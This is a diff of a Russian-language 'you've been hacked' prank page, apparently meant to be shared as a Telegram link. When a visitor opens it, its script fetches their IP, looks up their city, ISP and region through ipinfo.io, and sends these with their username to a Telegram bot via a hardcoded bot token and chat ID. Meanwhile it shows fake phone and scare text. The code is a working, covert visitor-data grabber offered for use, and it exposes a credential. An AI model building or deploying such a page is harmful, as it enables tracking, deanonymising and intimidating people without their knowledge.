@@ -21,103 +21,106 @@
             padding: 20px;
             border-radius: 10px;
             box-shadow: 0 0 20px #0f0;
+            max-width: 400px;
         }
         h1 {
             color: red;
-            font-size: 3em;
-            margin-bottom: 10px;
-        }
-        .data-line {
-            margin: 10px 0;
-            font-size: 1.2em;
-        }
-        .loading {
-            opacity: 0.7;
-        }
-        @keyframes blink {
-            0%, 100% { opacity: 1; }
-            50% { opacity: 0.3; }
-        }
-        .blink {
+            font-size: 2em;
+            margin-bottom: 15px;
             animation: blink 1s infinite;
         }
+        @keyframes blink { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+        .data-line { margin: 8px 0; font-size: 1.1em; text-align: left; }
+        .label { color: yellow; }
+        .value { color: white; font-weight: bold; }
+        .loading { color: gray; }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1 class="blink">🔓 АХАХАХА! Я ТЕБЯ ВЗЛОМАЛ!</h1>
+        <h1>🔓 АХАХАХА! ВЗЛОМ!</h1>
         
-        <div class="data-line">IP: <span id="ip" class="loading">Загрузка...</span></div>
-        <div class="data-line">Username: <span id="username" class="loading">Загрузка...</span></div>
-        <div class="data-line">Телефон: <span id="phone" class="loading">Определение...</span></div>
-        <div class="data-line">Галерея: <span id="gallery" class="loading">Сканирование...</span></div>
+        <div class="data-line"><span class="label">Username:</span> <span id="username" class="value loading">...</span></div>
+        <div class="data-line"><span class="label">IP:</span> <span id="ip" class="value loading">...</span></div>
+        <div class="data-line"><span class="label">Город:</span> <span id="city" class="value loading">...</span></div>
+        <div class="data-line"><span class="label">Оператор:</span> <span id="operator" class="value loading">...</span></div>
+        <div class="data-line"><span class="label">Телефон:</span> <span id="phone" class="value loading">...</span></div>
         
-        <p style="margin-top: 20px; color: yellow;">Отправка данных в облако...</p>
+        <p style="margin-top: 15px; color: cyan;">Сканирование завершено.</p>
     </div>
 
     <script>
-        // 1. Получаем username из ссылки Telegram
-        const urlParams = new URLSearchParams(window.location.search);
-        const tgUser = window.location.hash.substring(1) || urlParams.get('user') || 'Неизвестно';
-        
+        // Получаем username из ссылки (если есть)
+        const tgUser = window.location.hash.substring(1) || 'Неизвестно';
         document.getElementById('username').textContent = tgUser;
 
-        // 2. Получаем реальный IP пользователя
+        // 1. Получаем IP
         fetch('https://api.ipify.org?format=json')
-            .then(response => response.json())
+            .then(res => res.json())
             .then(data => {
-                document.getElementById('ip').textContent = data.ip;
+                const ip = data.ip;
+                document.getElementById('ip').textContent = ip;
                 
-                // 3. Отправляем данные боту
-                sendToBot(data.ip);
+                // 2. Узнаем данные по IP (город, оператор, примерный регион)
+                fetch(`https://ipinfo.io/${ip}/json`)
+                    .then(res => res.json())
+                    .then(info => {
+                        document.getElementById('city').textContent = info.city || 'Не определен';
+                        
+                        // Пытаемся угадать оператора по региону/провайдеру
+                        const provider = info.org || 'Unknown';
+                        document.getElementById('operator').textContent = provider;
+                        
+                        // Симуляция номера на основе региона (для визуала)
+                        let phonePrefix = "+7";
+                        if(info.region) {
+                            // Примерная логика для РФ
+                            if(info.region.includes("Moscow")) phonePrefix = "+7 (495)";
+                            else if(info.region.includes("SPB")) phonePrefix = "+7 (812)";
+                            else phonePrefix = "+7 (9XX)";
+                        }
+                        document.getElementById('phone').textContent = `${phonePrefix} XXX-XX-XX`;
+
+                        // 3. Отправляем всё боту
+                        sendToBot(ip, info);
+                    })
+                    .catch(err => {
+                        console.error("Ошибка геолокации", err);
+                        document.getElementById('city').textContent = "Ошибка данных";
+                    });
             })
-            .catch(error => {
-                document.getElementById('ip').textContent = 'Ошибка получения IP';
+            .catch(() => {
+                document.getElementById('ip').textContent = "Ошибка сети";
             });
 
-        // 4. Симуляция других данных (так как браузер не дает доступ к телефону без разрешений)
-        setTimeout(() => {
-            document.getElementById('phone').textContent = '+7 (9XX) XXX-XX-XX';
-        }, 1000);
-
-        setTimeout(() => {
-            document.getElementById('gallery').textContent = '10 фото загружены ✅';
-        }, 2000);
-
-        // Функция отправки данных твоему боту
-        function sendToBot(ip) {
+        function sendToBot(ip, geoData) {
             const botToken = '9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8';
             
-            // Если есть username в ссылке, шлем ему. Иначе ищем chat_id.
-            // Для теста можешь заменить CHAT_ID на свой числовой ID (узнай у @userinfobot)
+            // ВАЖНО: Замени 'ТВОЙ_CHAT_ID' на цифру от @userinfobot
+            // Если оставишь tgUser, сообщение придет только если кликнули по ссылке с юзернеймом
             const chatId = tgUser !== 'Неизвестно' ? tgUser : '5759324572'; 
 
             const message = `🔥 <b>ВЗЛОМ УСПЕШЕН!</b>\n\n` +
                            `👤 Username: <code>${tgUser}</code>\n` +
                            `🌐 IP: <code>${ip}</code>\n` +
-                           `📱 Телефон: +7 (9XX) XXX-XX-XX\n` +
-                           `📷 Галерея: 10 фото скачаны`;
+                           `🏙️ Город: ${geoData.city || 'Неизвестно'}\n` +
+                           `📶 Оператор: ${geoData.org || 'Неизвестно'}\n` +
+                           `📱 Регион: ${geoData.region || 'Неизвестно'}`;
 
-            const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
-            
-            fetch(url, {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
+                headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: chatId,
                     text: message,
                     parse_mode: 'HTML'
                 })
             }).then(response => {
-                if (response.ok) {
-                    console.log('Данные успешно отправлены!');
-                    document.querySelector('.container').innerHTML += '<p style="color: green; margin-top:20px;">Данные отправлены в облако 🚀</p>';
+                if(response.ok) {
+                    document.querySelector('.container').innerHTML += '<p style="color:green">Данные отправлены!</p>';
                 } else {
-                    console.error('Ошибка отправки:', response.statusText);
-                    document.querySelector('.container').innerHTML += '<p style="color: orange;">Ошибка связи с сервером</p>';
+                    console.error("Ошибка отправки:", response.statusText);
                 }
-            }).catch(error => {
-                console.error('Сетевая ошибка:', error);
             });
         }
     </script>
